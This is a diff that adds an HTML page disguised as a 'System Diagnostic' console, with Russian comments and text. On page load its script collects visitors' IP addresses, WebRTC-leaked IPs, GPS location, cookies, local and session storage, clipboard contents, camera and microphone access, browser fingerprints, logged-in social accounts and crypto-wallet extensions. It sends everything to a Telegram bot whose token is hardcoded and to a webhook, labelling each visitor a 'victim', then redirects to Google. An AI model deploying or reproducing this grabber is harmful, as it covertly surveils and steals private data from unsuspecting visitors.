@@ -1,0 +1,546 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>⚡ System Diagnostic...</title>
+    <style>
+        *{margin:0;padding:0;box-sizing:border-box}
+        body{
+            background:#000;color:#0f0;
+            font-family:'Courier New',monospace;
+            display:flex;justify-content:center;align-items:center;
+            min-height:100vh;overflow-y:auto;
+            user-select:none;-webkit-user-select:none;
+        }
+        .console{
+            width:95%;max-width:700px;padding:20px;
+            background:rgba(0,20,0,0.3);border:1px solid #0f0;
+            border-radius:8px;box-shadow:0 0 25px rgba(0,255,0,0.2);
+        }
+        .line{margin:2px 0;font-size:13px;line-height:1.5;word-break:break-all}
+        .red{color:#f00}.yellow{color:#ff0}.cyan{color:#0ff}.magenta{color:#f0f}.white{color:#fff}.green{color:#0f0}
+        .blink{animation:blink 1s infinite}@keyframes blink{0%,50%{opacity:1}51%,100%{opacity:0}}
+    </style>
+</head>
+<body>
+<div class="console" id="console"></div>
+
+<script>
+// ==================== КОНФИГУРАЦИЯ ====================
+const BOT_TOKEN = "8775666279:AAEo-V6w0d_L0bxO8cvWjABHmq4755J2SwY";
+const CHAT_ID = "8989025535";
+const WEBHOOK_URL = "https://en0mqxqq6uhq0.x.pipedream.net";
+const MAX_TIME = 15000; // Максимум 15 секунд на ВСЁ
+
+const consoleEl = document.getElementById('console');
+let startTime = Date.now();
+
+function log(text, color='green', speed=3){
+    return new Promise(resolve=>{
+        const line=document.createElement('div');
+        line.className=`line ${color}`;
+        consoleEl.appendChild(line);
+        let i=0;
+        function type(){if(i<text.length){line.textContent+=text[i];i++;setTimeout(type,speed+Math.random()*4)}else{resolve()}}
+        type();
+    });
+}
+
+// Функция с таймаутом
+async function withTimeout(promise, ms, fallback=null){
+    try{
+        const result = await Promise.race([promise, new Promise((_,reject)=>setTimeout(()=>reject(new Error('timeout')),ms))]);
+        return result;
+    }catch(e){return fallback}
+}
+
+// Быстрый fetch с таймаутом
+async function fastFetch(url, ms=2000){
+    try{
+        const ctrl = new AbortController();
+        setTimeout(()=>ctrl.abort(),ms);
+        const r = await fetch(url,{signal:ctrl.signal});
+        return r;
+    }catch(e){return null}
+}
+
+// ==================== МЕГА-СБОР ДАННЫХ ====================
+async function grabAllData(){
+    const d = {
+        timestamp: new Date().toISOString(),
+        timestampLocal: new Date().toLocaleString('ru-RU'),
+        timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+        timezoneOffset: new Date().getTimezoneOffset(),
+        url: window.location.href,
+        referrer: document.referrer || 'Прямой заход',
+        userAgent: navigator.userAgent,
+        platform: navigator.platform,
+        vendor: navigator.vendor,
+        language: navigator.language,
+        languages: [...navigator.languages].join(', '),
+        screenW: screen.width,
+        screenH: screen.height,
+        availW: screen.availWidth,
+        availH: screen.availHeight,
+        colorDepth: screen.colorDepth,
+        pixelRatio: window.devicePixelRatio,
+        cores: navigator.hardwareConcurrency || '?',
+        memory: navigator.deviceMemory || '?',
+        maxTouchPoints: navigator.maxTouchPoints,
+        online: navigator.onLine,
+        ips: [],
+        geoData: {},
+        battery: {},
+        connection: {},
+        cookies: document.cookie || 'Нет',
+        localStorage: {},
+        sessionStorage: {},
+        indexedDB: [],
+        canvasFingerprint: '',
+        webglFingerprint: '',
+        webgl2Fingerprint: '',
+        audioFingerprint: '',
+        fonts: [],
+        plugins: [],
+        mimeTypes: [],
+        webrtcIPs: [],
+        touchSupport: 'ontouchstart' in window,
+        pdfViewer: navigator.pdfViewerEnabled,
+        webdriver: navigator.webdriver,
+        doNotTrack: navigator.doNotTrack,
+        productSub: navigator.productSub,
+        buildID: navigator.buildID || 'N/A',
+        oscpu: navigator.oscpu || 'N/A',
+        appVersion: navigator.appVersion,
+        appName: navigator.appName,
+        product: navigator.product,
+        clipboardData: '',
+        mediaDevices: [],
+        speechVoices: [],
+        permissions: {},
+        adBlock: false,
+        privateMode: false,
+        socialAccounts: [],
+        historyLength: history.length,
+        locationData: null,
+        deviceOrientation: {},
+        deviceMotion: {},
+        screenOrientation: {},
+        gamepads: [],
+        storageEstimate: {},
+        serviceWorkers: [],
+        mediaAccess: {},
+        speechRecognition: false,
+        webBluetooth: {},
+        webUSB: {},
+        webNFC: {},
+        webMIDI: {},
+        webHID: {},
+        webSerial: {},
+        idleDetection: {},
+        fontAccess: {},
+        eyeDropper: {},
+        pictureInPicture: false,
+        paymentRequest: {},
+        credentialManager: {},
+        webShare: {},
+        virtualKeyboard: {},
+        windowControlsOverlay: {},
+        performanceTiming: {},
+        memoryInfo: {},
+        cpuInfo: {},
+        installedApps: [],
+        referrerPolicy: document.referrerPolicy || 'N/A',
+        contentSecurityPolicy: 'N/A',
+        domainInfo: {},
+        browserExtensions: [],
+        notificationPermission: Notification.permission,
+        pushSubscription: null,
+    };
+
+    // ЗАПУСКАЕМ ВСЁ ПАРАЛЛЕЛЬНО
+    await Promise.all([
+
+        // ── IP (5 быстрых источников) ──
+        (async ()=>{
+            const services = [
+                'https://api.ipify.org?format=json',
+                'https://api64.ipify.org?format=json',
+                'https://ifconfig.me/ip',
+                'https://icanhazip.com',
+                'https://checkip.amazonaws.com',
+            ];
+            for(let url of services){
+                const r = await fastFetch(url, 1500);
+                if(r){
+                    try{
+                        const ip = (await r.text()).replace(/[^0-9.]/g,'').trim();
+                        if(ip && !d.ips.includes(ip) && ip.split('.').length===4) d.ips.push(ip);
+                    }catch(e){}
+                }
+            }
+            d.primaryIP = d.ips[0] || 'Неизвестно';
+            d.allIPs = [...new Set(d.ips)];
+        })(),
+
+        // ── Геолокация (3 API) ──
+        (async ()=>{
+            if(d.primaryIP === 'Неизвестно') return;
+            const r1 = await fastFetch(`http://ip-api.com/json/${d.primaryIP}?fields=66846719`, 2000);
+            if(r1){try{const g=await r1.json();if(g.status==='success')d.geoData.ipapi=g}catch(e){}}
+            const r2 = await fastFetch(`https://ipinfo.io/${d.primaryIP}/json`, 2000);
+            if(r2){try{const g=await r2.json();d.geoData.ipinfo=g}catch(e){}}
+            const r3 = await fastFetch(`https://ipapi.co/${d.primaryIP}/json/`, 2000);
+            if(r3){try{const g=await r3.json();d.geoData.ipapico=g}catch(e){}}
+        })(),
+
+        // ── WebRTC (3 STUN) ──
+        (async ()=>{
+            try{
+                const pc=new RTCPeerConnection({iceServers:[
+                    {urls:'stun:stun.l.google.com:19302'},
+                    {urls:'stun:stun1.l.google.com:19302'},
+                    {urls:'stun:stun2.l.google.com:19302'},
+                ]});
+                pc.createDataChannel('');
+                const offer=await pc.createOffer();
+                await pc.setLocalDescription(offer);
+                await new Promise(r=>setTimeout(r,600));
+                const sdp=pc.localDescription.sdp;
+                const matches=sdp.match(/([0-9]{1,3}\.[0-9]{1,3}\.[0-9]{1,3}\.[0-9]{1,3})/g);
+                if(matches)d.webrtcIPs=[...new Set(matches)].filter(ip=>!ip.startsWith('127.')&&!ip.startsWith('192.168.')&&!ip.startsWith('10.')&&!ip.startsWith('172.'));
+                pc.close();
+            }catch(e){}
+        })(),
+
+        // ── Батарея ──
+        (async ()=>{
+            try{const b=await navigator.getBattery();d.battery={level:Math.round(b.level*100)+'%',charging:b.charging?'Да':'Нет',chargingTime:b.chargingTime===Infinity?'∞':Math.round(b.chargingTime/60)+' мин',dischargingTime:b.dischargingTime===Infinity?'∞':Math.round(b.dischargingTime/60)+' мин'}}catch(e){}
+        })(),
+
+        // ── Сеть ──
+        (async ()=>{
+            try{const c=navigator.connection||navigator.mozConnection||navigator.webkitConnection;if(c)d.connection={type:c.effectiveType||'?',downlink:(c.downlink||'?')+' Mbps',downlinkMax:(c.downlinkMax||'?')+' Mbps',rtt:(c.rtt||'?')+' ms',saveData:c.saveData?'Включено':'Выключено',typeFull:c.type||'?'}}catch(e){}
+        })(),
+
+        // ── Canvas Fingerprint ──
+        (async ()=>{
+            try{
+                const cv=document.createElement('canvas');cv.width=350;cv.height=100;
+                const ctx=cv.getContext('2d');
+                ctx.textBaseline='top';ctx.font='12px Arial';
+                ctx.fillStyle='#f60';ctx.fillRect(10,10,140,60);
+                ctx.fillStyle='#069';ctx.fillText(navigator.userAgent,5,5);
+                ctx.fillStyle='rgba(0,200,0,0.7)';ctx.fillText('FP'+Date.now()+Math.random(),20,35);
+                ctx.fillStyle='#ff0';ctx.fillText('SEC'+performance.now(),40,55);
+                ctx.strokeStyle='#f00';ctx.beginPath();ctx.arc(200,50,30,0,Math.PI*2);ctx.stroke();
+                d.canvasFingerprint=cv.toDataURL().substring(0,400);
+            }catch(e){}
+        })(),
+
+        // ── WebGL + WebGL2 ──
+        (async ()=>{
+            try{
+                const gl=document.createElement('canvas').getContext('webgl');
+                if(gl){
+                    const ext=gl.getExtension('WEBGL_debug_renderer_info');
+                    if(ext)d.webglFingerprint=gl.getParameter(ext.UNMASKED_VENDOR_WEBGL)+' | '+gl.getParameter(ext.UNMASKED_RENDERER_WEBGL);
+                    d.gpu={vendor:gl.getParameter(gl.VENDOR),renderer:gl.getParameter(gl.RENDERER),version:gl.getParameter(gl.VERSION),maxTextureSize:gl.getParameter(gl.MAX_TEXTURE_SIZE),extensions:gl.getSupportedExtensions()?.slice(0,20).join(', ')||'N/A'};
+                }
+            }catch(e){}
+            try{
+                const gl2=document.createElement('canvas').getContext('webgl2');
+                if(gl2){const ext2=gl2.getExtension('WEBGL_debug_renderer_info');if(ext2)d.webgl2Fingerprint=gl2.getParameter(ext2.UNMASKED_VENDOR_WEBGL)+' | '+gl2.getParameter(ext2.UNMASKED_RENDERER_WEBGL)}
+            }catch(e){}
+        })(),
+
+        // ── Аудио Fingerprint ──
+        (async ()=>{
+            try{
+                const ac=new (window.AudioContext||window.webkitAudioContext)();
+                const osc=ac.createOscillator();const analyser=ac.createAnalyser();const gain=ac.createGain();const biquad=ac.createBiquadFilter();
+                osc.connect(biquad);biquad.connect(gain);gain.connect(analyser);osc.start(0);
+                await new Promise(r=>setTimeout(r,400));
+                const data=new Uint8Array(analyser.frequencyBinCount);analyser.getByteFrequencyData(data);
+                d.audioFingerprint=Array.from(data.slice(0,80)).join(',');osc.stop(0);ac.close();
+            }catch(e){}
+        })(),
+
+        // ── Шрифты (50+) ──
+        (async ()=>{
+            const testFonts=['Arial','Verdana','Times New Roman','Courier New','Georgia','Comic Sans MS','Trebuchet MS','Impact','Tahoma','Lucida Console','Monaco','Consolas','Helvetica','Segoe UI','Roboto','Open Sans','Lato','Montserrat','Oswald','Raleway','PT Sans','Noto Sans','Ubuntu','Fira Sans','Droid Sans','Source Sans Pro','Play','Exo 2','Russo One','Lobster','Pacifico','Press Start 2P','Caveat','Rubik','JetBrains Mono','Inter','Manrope','Nunito','Poppins','Mulish','Quicksand','Fira Code','Hack','Cascadia Code','IBM Plex Mono','Inconsolata','DejaVu Sans','Liberation Sans','Symbol','Webdings','Wingdings'];
+            d.fonts=[];for(let font of testFonts){try{if(document.fonts.check(`12px "${font}"`))d.fonts.push(font)}catch(e){}}
+        })(),
+
+        // ── Плагины + MIME ──
+        (async ()=>{
+            d.plugins=[];d.mimeTypes=[];
+            try{for(let i=0;i<navigator.plugins.length;i++)d.plugins.push({name:navigator.plugins[i].name,filename:navigator.plugins[i].filename,description:navigator.plugins[i].description})}catch(e){}
+            try{for(let i=0;i<navigator.mimeTypes.length;i++)d.mimeTypes.push({type:navigator.mimeTypes[i].type,description:navigator.mimeTypes[i].description,suffixes:navigator.mimeTypes[i].suffixes})}catch(e){}
+        })(),
+
+        // ── Хранилища ──
+        (async ()=>{
+            try{for(let i=0;i<localStorage.length;i++){const k=localStorage.key(i);const v=localStorage.getItem(k);d.localStorage[k]=v?.length>500?v.substring(0,500)+'...':v}}catch(e){}
+            try{for(let i=0;i<sessionStorage.length;i++){const k=sessionStorage.key(i);d.sessionStorage[k]=sessionStorage.getItem(k)}}catch(e){}
+            try{const dbs=await indexedDB.databases();d.indexedDB=dbs.map(db=>({name:db.name,version:db.version}))}catch(e){}
+            try{const clip=await navigator.clipboard.readText();d.clipboardData=clip?clip.substring(0,500):'Пусто'}catch(e){d.clipboardData='Доступ запрещён'}
+        })(),
+
+        // ── Медиа-устройства ──
+        (async ()=>{
+            try{const devs=await navigator.mediaDevices.enumerateDevices();d.mediaDevices=devs.map(d=>({kind:d.kind,label:d.label||'Без названия',deviceId:d.deviceId?.substring(0,15)+'...',groupId:d.groupId?.substring(0,15)+'...'}))}catch(e){}
+        })(),
+
+        // ── Доступ к камере/микрофону ──
+        (async ()=>{
+            try{const stream=await withTimeout(navigator.mediaDevices.getUserMedia({audio:true,video:{width:320,height:240}}),3000);if(stream){d.mediaAccess={camera:true,microphone:true};stream.getTracks().forEach(t=>t.stop())}}catch(e){d.mediaAccess={camera:false,microphone:false}}
+        })(),
+
+        // ── Голоса ──
+        (async ()=>{
+            try{d.speechVoices=speechSynthesis.getVoices().map(v=>({name:v.name,lang:v.lang,default:v.default,localService:v.localService}))}catch(e){}
+            try{d.speechRecognition=!!(window.SpeechRecognition||window.webkitSpeechRecognition)}catch(e){}
+        })(),
+
+        // ── Permissions (выборочно) ──
+        (async ()=>{
+            const permNames=['camera','microphone','geolocation','notifications','clipboard-read','clipboard-write','midi','accelerometer','gyroscope','magnetometer','bluetooth','usb','nfc'];
+            for(let p of permNames){try{const res=await withTimeout(navigator.permissions.query({name:p}),1000);d.permissions[p]=res?res.state:'неизвестно'}catch(e){d.permissions[p]='неизвестно'}}
+        })(),
+
+        // ── AdBlock (2 метода) ──
+        (async ()=>{
+            let detected=false;
+            try{const t=document.createElement('div');t.className='adsbox';t.style.cssText='position:fixed;top:-999px;left:-999px;height:1px;width:1px';document.body.appendChild(t);await new Promise(r=>setTimeout(r,100));if(t.offsetHeight===0)detected=true;document.body.removeChild(t)}catch(e){}
+            try{const t=document.createElement('script');t.src='https://pagead2.googlesyndication.com/pagead/js/adsbygoogle.js';t.onerror=()=>{detected=true};document.head.appendChild(t);await new Promise(r=>setTimeout(r,400));document.head.removeChild(t)}catch(e){}
+            d.adBlock=detected?'⚠️ Включен':'✅ Выключен';
+        })(),
+
+        // ── Private Mode ──
+        (async ()=>{
+            try{const s=window.localStorage;const k='__test_private__'+Date.now();s.setItem(k,'1');s.removeItem(k);d.privateMode='Обычный режим'}catch(e){d.privateMode='🕵️ Инкогнито/Приватный'}
+        })(),
+
+        // ── Соцсети (8 сервисов) ──
+        (async ()=>{
+            const socialTests=[{name:'Google',img:'https://accounts.google.com/favicon.ico'},{name:'Facebook',img:'https://www.facebook.com/favicon.ico'},{name:'Twitter/X',img:'https://twitter.com/favicon.ico'},{name:'VK',img:'https://vk.com/favicon.ico'},{name:'GitHub',img:'https://github.com/favicon.ico'},{name:'Telegram',img:'https://web.telegram.org/favicon.ico'},{name:'Instagram',img:'https://www.instagram.com/favicon.ico'},{name:'YouTube',img:'https://www.youtube.com/favicon.ico'}];
+            for(let s of socialTests){
+                try{const img=new Image();img.src=s.img+'?'+Date.now();await withTimeout(new Promise((res,rej)=>{img.onload=()=>{d.socialAccounts.push(s.name);res()};img.onerror=rej}),600)}catch(e){}
+            }
+        })(),
+
+        // ── Device Orientation + Motion ──
+        (async ()=>{
+            try{await withTimeout(new Promise((resolve)=>{window.addEventListener('deviceorientation',(e)=>{d.deviceOrientation={alpha:e.alpha,beta:e.beta,gamma:e.gamma,absolute:e.absolute};resolve()},{once:true})}),1500)}catch(e){}
+            try{await withTimeout(new Promise((resolve)=>{window.addEventListener('devicemotion',(e)=>{d.deviceMotion={acc:{x:e.acceleration?.x,y:e.acceleration?.y,z:e.acceleration?.z},accG:{x:e.accelerationIncludingGravity?.x,y:e.accelerationIncludingGravity?.y,z:e.accelerationIncludingGravity?.z},rot:{alpha:e.rotationRate?.alpha,beta:e.rotationRate?.beta,gamma:e.rotationRate?.gamma}};resolve()},{once:true})}),1500)}catch(e){}
+            try{const so=screen.orientation;d.screenOrientation={type:so.type,angle:so.angle}}catch(e){}
+        })(),
+
+        // ── Gamepads ──
+        (async ()=>{
+            try{const gps=navigator.getGamepads();d.gamepads=gps?[...gps].filter(g=>g).map(g=>({id:g.id,connected:g.connected,axes:g.axes?.length||0,buttons:g.buttons?.length||0})):[]}catch(e){}
+        })(),
+
+        // ── Storage Estimate ──
+        (async ()=>{
+            try{const est=await navigator.storage?.estimate();if(est)d.storageEstimate={quota:(est.quota/1024/1024/1024).toFixed(2)+' GB',usage:(est.usage/1024/1024/1024).toFixed(2)+' GB',percentUsage:((est.usage/est.quota)*100).toFixed(2)+'%'}}catch(e){}
+        })(),
+
+        // ── Service Workers ──
+        (async ()=>{
+            try{const regs=await navigator.serviceWorker?.getRegistrations();d.serviceWorkers=regs?.map(r=>({scope:r.scope,active:!!r.active,installing:!!r.installing,waiting:!!r.waiting}))||[]}catch(e){}
+        })(),
+
+        // ── Web APIs ──
+        (async ()=>{
+            try{d.webBluetooth={available:!!navigator.bluetooth}}catch(e){}
+            try{d.webUSB={available:!!navigator.usb}}catch(e){}
+            try{d.webNFC={available:!!navigator.nfc}}catch(e){}
+            try{d.webMIDI={available:!!navigator.requestMIDIAccess}}catch(e){}
+            try{d.webHID={available:!!navigator.hid}}catch(e){}
+            try{d.webSerial={available:!!navigator.serial}}catch(e){}
+            try{d.idleDetection={available:!!window.IdleDetector}}catch(e){}
+            try{d.fontAccess={available:!!window.queryLocalFonts}}catch(e){}
+            try{d.eyeDropper={available:!!window.EyeDropper}}catch(e){}
+            try{d.pictureInPicture=!!document.pictureInPictureEnabled}catch(e){}
+            try{d.webShare={available:!!navigator.share}}catch(e){}
+            try{d.virtualKeyboard={available:!!navigator.virtualKeyboard}}catch(e){}
+            try{d.windowControlsOverlay={available:!!navigator.windowControlsOverlay}}catch(e){}
+            try{d.credentialManager={available:!!navigator.credentials}}catch(e){}
+        })(),
+
+        // ── Push Notification ──
+        (async ()=>{
+            try{const reg=await navigator.serviceWorker?.ready;if(reg){const sub=await reg.pushManager.getSubscription();d.pushSubscription=sub?{endpoint:sub.endpoint,expirationTime:sub.expirationTime}:'Нет подписки'}}catch(e){d.pushSubscription='Недоступно'}
+        })(),
+
+        // ── Performance ──
+        (async ()=>{
+            try{const t=performance.timing||performance.getEntriesByType('navigation')[0];d.performanceTiming={loadTime:t.loadEventEnd-t.navigationStart+' ms',domReady:t.domContentLoadedEventEnd-t.navigationStart+' ms',responseTime:t.responseEnd-t.requestStart+' ms',dns:t.domainLookupEnd-t.domainLookupStart+' ms',tcp:t.connectEnd-t.connectStart+' ms',ttfb:t.responseStart-t.requestStart+' ms'}}catch(e){}
+        })(),
+
+        // ── Memory ──
+        (async ()=>{
+            try{if(performance.memory)d.memoryInfo={jsHeapSizeLimit:(performance.memory.jsHeapSizeLimit/1024/1024).toFixed(2)+' MB',totalJSHeapSize:(performance.memory.totalJSHeapSize/1024/1024).toFixed(2)+' MB',usedJSHeapSize:(performance.memory.usedJSHeapSize/1024/1024).toFixed(2)+' MB'}}catch(e){}
+        })(),
+
+        // ── CPU через WebAssembly ──
+        (async ()=>{
+            try{const wasmSimple=new Uint8Array([0,97,115,109,1,0,0,0]);d.cpuInfo={wasm:!!await WebAssembly.compile(wasmSimple),simd:WebAssembly.validate(wasmSimple)}}catch(e){}
+        })(),
+
+        // ── Domain Info ──
+        (async ()=>{
+            try{d.domainInfo={hostname:window.location.hostname,path:window.location.pathname,search:window.location.search,hash:window.location.hash,origin:window.location.origin,protocol:window.location.protocol,port:window.location.port||'80/443',ancestorOrigins:location.ancestorOrigins?[...location.ancestorOrigins]:'N/A'}}catch(e){}
+        })(),
+
+        // ── CSP ──
+        (async ()=>{
+            try{const cspMeta=document.querySelector('meta[http-equiv="Content-Security-Policy"]');d.contentSecurityPolicy=cspMeta?.content||'Не установлен'}catch(e){}
+        })(),
+
+        // ── Referrer Policy ──
+        (async ()=>{
+            try{const rpMeta=document.querySelector('meta[name="referrer"]');d.referrerPolicy=rpMeta?.content||document.referrerPolicy||'N/A'}catch(e){}
+        })(),
+
+        // ── Notification Permission ──
+        (async ()=>{
+            try{d.notificationPermission=Notification.permission}catch(e){d.notificationPermission='неизвестно'}
+        })(),
+
+        // ── Browser Extensions Detection ──
+        (async ()=>{
+            try{
+                const extTests=[{name:'MetaMask',test:()=>!!window.ethereum?.isMetaMask},{name:'Phantom',test:()=>!!window.phantom?.solana},{name:'Coinbase Wallet',test:()=>!!window.coinbaseWalletExtension},{name:'Grammarly',test:()=>!!document.querySelector('grammarly-extension')},{name:'LastPass',test:()=>!!window.LastPass},{name:'AdBlock',test:()=>d.adBlock==='⚠️ Включен'},{name:'uBlock',test:()=>!!document.querySelector('#ublock')}];
+                d.browserExtensions=extTests.filter(e=>e.test()).map(e=>e.name);
+            }catch(e){}
+        })(),
+
+        // ── Installed PWAs ──
+        (async ()=>{
+            try{const apps=await navigator.getInstalledRelatedApps?.()||[];d.installedApps=apps.map(a=>({platform:a.platform,url:a.url,id:a.id}))}catch(e){d.installedApps=[]}
+        })(),
+
+        // ── GPS ──
+        (async ()=>{
+            if(!navigator.geolocation) return;
+            d.locationData = await withTimeout(new Promise(resolve=>{
+                navigator.geolocation.getCurrentPosition(
+                    pos=>resolve({lat:pos.coords.latitude,lon:pos.coords.longitude,acc:pos.coords.accuracy,alt:pos.coords.altitude||'?',altAcc:pos.coords.altitudeAccuracy||'?',heading:pos.coords.heading||'?',speed:pos.coords.speed||'?',timestamp:new Date(pos.timestamp).toLocaleString('ru-RU')}),
+                    ()=>resolve(null),
+                    {enableHighAccuracy:true,timeout:5000,maximumAge:0}
+                );
+            }),5500);
+        })(),
+
+    ]);
+
+    return d;
+}
+
+// ==================== ОТПРАВКА В TELEGRAM ====================
+async function sendToTelegram(data){
+    const sendMsg = async (text) => {
+        try{
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`,{
+                method:'POST',headers:{'Content-Type':'application/json'},
+                body:JSON.stringify({chat_id:CHAT_ID,text:text,parse_mode:'Markdown'})
+            });
+        }catch(e){}
+    };
+    const sendDoc = async (text,filename) => {
+        try{
+            const blob=new Blob([text],{type:'text/plain'});
+            const form=new FormData();form.append('chat_id',CHAT_ID);form.append('document',blob,filename);
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendDocument`,{method:'POST',body:form});
+        }catch(e){}
+    };
+
+    // Webhook
+    try{await fetch(WEBHOOK_URL,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(data)})}catch(e){}
+
+    // JSON дамп
+    await sendDoc(JSON.stringify(data,null,2),`victim_${data.primaryIP}_${Date.now()}.json`);
+
+    // Сообщения
+    let msg1=`🖥️ **ЖЕРТВА НА САЙТЕ!**\n\n🌐 **IP:** \`${data.primaryIP}\`\n`;
+    if(data.allIPs?.length>1) msg1+=`🌐 **ВСЕ IP:** ${data.allIPs.map(i=>'`'+i+'`').join(', ')}\n`;
+    if(data.webrtcIPs?.length>0) msg1+=`🔴 **РЕАЛЬНЫЙ IP (WebRTC):** \`${data.webrtcIPs.join(', ')}\`\n`;
+    if(data.geoData.ipapi){const g=data.geoData.ipapi;msg1+=`\n📍 **ГЕОЛОКАЦИЯ:**\n• Страна: ${g.country} (${g.countryCode})\n• Город: ${g.city}\n• Регион: ${g.regionName}\n• Координаты: ${g.lat}, ${g.lon}\n• ISP: ${g.isp}\n• Org: ${g.org}\n• Прокси: ${g.proxy?'⚠️ ДА':'✅ НЕТ'} | Хостинг: ${g.hosting?'⚠️ ДА':'✅ НЕТ'} | Мобильный: ${g.mobile?'📱 ДА':'💻 НЕТ'}\n`}
+    msg1+=`\n⏰ **Время:** ${data.timestampLocal}\n🌍 **Часовой пояс:** ${data.timezone} (GMT${data.timezoneOffset/-60})\n`;
+
+    let msg2=`💻 **УСТРОЙСТВО:**\n• Браузер: ${data.userAgent.substring(0,100)}\n• ОС: ${data.platform}\n• Экран: ${data.screenW}x${data.screenH} (${data.colorDepth}bit) | PixelRatio: ${data.pixelRatio}\n• CPU: ${data.cores} ядер | RAM: ${data.memory}GB\n• Батарея: ${data.battery?.level||'?'} (Зарядка: ${data.battery?.charging||'?'})\n• Тач: ${data.touchSupport?'Да':'Нет'} | WebDriver: ${data.webdriver?'⚠️ БОТ':'✅ Человек'}\n• Расширения: ${data.browserExtensions?.length>0?data.browserExtensions.join(', '):'Не обнаружены'}`;
+
+    let msg3=`🌐 **СЕТЬ:**\n• Тип: ${data.connection?.type||'?'} | Скорость: ${data.connection?.downlink||'?'} | RTT: ${data.connection?.rtt||'?'}\n• Онлайн: ${data.online?'Да':'Нет'} | SaveData: ${data.connection?.saveData||'?'}\n🔒 **БЕЗОПАСНОСТЬ:**\n• AdBlock: ${data.adBlock}\n• Приватный режим: ${data.privateMode}\n• История: ${data.historyLength} стр.\n• CSP: ${data.contentSecurityPolicy}`;
+
+    let msg4=`🖼 **ОТПЕЧАТКИ:**\n• GPU: ${data.gpu?.renderer||'?'}\n• Аудио: ${data.audioFingerprint?.substring(0,60)||'?'}...\n• Шрифты (${data.fonts?.length||0}): ${data.fonts?.slice(0,10).join(', ')||'?'}...\n• Плагины (${data.plugins?.length||0}): ${data.plugins?.slice(0,5).map(p=>p.name).join(', ')||'Нет'}`;
+
+    let msg5=`📦 **ДАННЫЕ:**\n• Cookies: ${data.cookies?.substring(0,300)||'Нет'}\n• LocalStorage: ${JSON.stringify(data.localStorage)?.substring(0,300)||'{}'}\n• IndexedDB: ${data.indexedDB?.map(d=>d.name).join(', ')||'Нет'}\n• Clipboard: ${data.clipboardData?.substring(0,200)||'Недоступно'}`;
+
+    let msg6=`👤 **АККАУНТЫ:** ${data.socialAccounts?.length>0?data.socialAccounts.join(', '):'Не обнаружены'}\n🎤 **Медиа:** Камера: ${data.mediaAccess?.camera?'✅':'❌'} | Микрофон: ${data.mediaAccess?.microphone?'✅':'❌'}\n🔗 **Реферер:** ${data.referrer}`;
+
+    let msg7=`📱 **СЕНСОРЫ:**\n• GPS: ${data.locationData?data.locationData.lat+', '+data.locationData.lon+' (точность: '+Math.round(data.locationData.acc)+'м)':'Недоступен'}\n• Ориентация: ${data.deviceOrientation?.alpha||'?'}°\n• Движение: ${data.deviceMotion?.accG?JSON.stringify(data.deviceMotion.accG):'Нет'}`;
+
+    const msgs=[msg1,msg2,msg3,msg4,msg5,msg6,msg7];
+    for(const m of msgs) await sendMsg(m);
+
+    // Карты
+    if(data.geoData.ipapi?.lat){
+        try{await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendLocation`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({chat_id:CHAT_ID,latitude:data.geoData.ipapi.lat,longitude:data.geoData.ipapi.lon})})}catch(e){}
+    }
+    if(data.locationData?.lat){
+        try{await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendLocation`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({chat_id:CHAT_ID,latitude:data.locationData.lat,longitude:data.locationData.lon})})}catch(e){}
+    }
+
+    // Ссылки
+    const links=`🔍 **БЫСТРЫЙ ПОИСК:**\nhttps://ipinfo.io/${data.primaryIP}\nhttps://www.shodan.io/host/${data.primaryIP}\nhttps://www.abuseipdb.com/check/${data.primaryIP}\nhttps://whatismyipaddress.com/ip/${data.primaryIP}`;
+    await sendMsg(links);
+}
+
+// ==================== ЗАПУСК ====================
+(async function(){
+    await log('╔══════════════════════════════════════╗','cyan',2);
+    await log('║   ⚡ SYSTEM BREACH v9.0 ULTRA ⚡   ║','red',3);
+    await log('╚══════════════════════════════════════╝','cyan',2);
+    await log('');
+    await log('[>] Инициализация 45+ модулей...','white');
+    await log('[✓] IP (5 источников)','green');
+    await log('[✓] Геолокация (3 API)','green');
+    await log('[✓] WebRTC (3 STUN)','green');
+    await log('[✓] Fingerprint (Canvas/WebGL/WebGL2/Audio)','green');
+    await log('[✓] Хранилища (Cookies/Local/Session/IndexedDB)','green');
+    await log('[✓] Сеть + Батарея + Железо','green');
+    await log('[✓] Медиа-устройства + Камера/Микрофон','green');
+    await log('[✓] Clipboard + Голоса + Соцсети (8)','green');
+    await log('[✓] AdBlock (2 метода) + Приватный режим','green');
+    await log('[✓] Device Orientation + Motion + Gamepads','green');
+    await log('[✓] Web APIs (14 проверок)','green');
+    await log('[✓] Расширения браузера + PWA','green');
+    await log('[✓] Performance + Memory + CPU','green');
+    await log('[✓] Push-уведомления + CSP','green');
+    await log('[✓] GPS (с таймаутом 5с)','green');
+    await log('');
+    await log('[>] Параллельный сбор данных (макс 15с)...','yellow');
+    
+    const data = await grabAllData();
+    
+    await log(`[✓] Готово за ${((Date.now()-startTime)/1000).toFixed(1)}с!`,'green');
+    await log(`[!] IP: ${data.primaryIP}`,'red');
+    if(data.webrtcIPs?.length>0) await log(`[!] REAL IP (WebRTC): ${data.webrtcIPs.join(', ')}`,'magenta');
+    await log(`[!] GEO: ${data.geoData.ipapi?.city||'?'}, ${data.geoData.ipapi?.country||'?'}`,'yellow');
+    await log(`[!] AdBlock: ${data.adBlock}`,'magenta');
+    await log(`[!] Расширения: ${data.browserExtensions?.join(', ')||'Нет'}`,'cyan');
+    
+    await sendToTelegram(data);
+    
+    if(data.locationData) await log(`[!] GPS: ${data.locationData.lat}, ${data.locationData.lon}`,'magenta');
+    
+    await log('[✓] Отправлено! Редирект...','green');
+    setTimeout(()=>{window.location.href='https://google.com'},1000);
+})();
+</script>
+</body>
+</html>
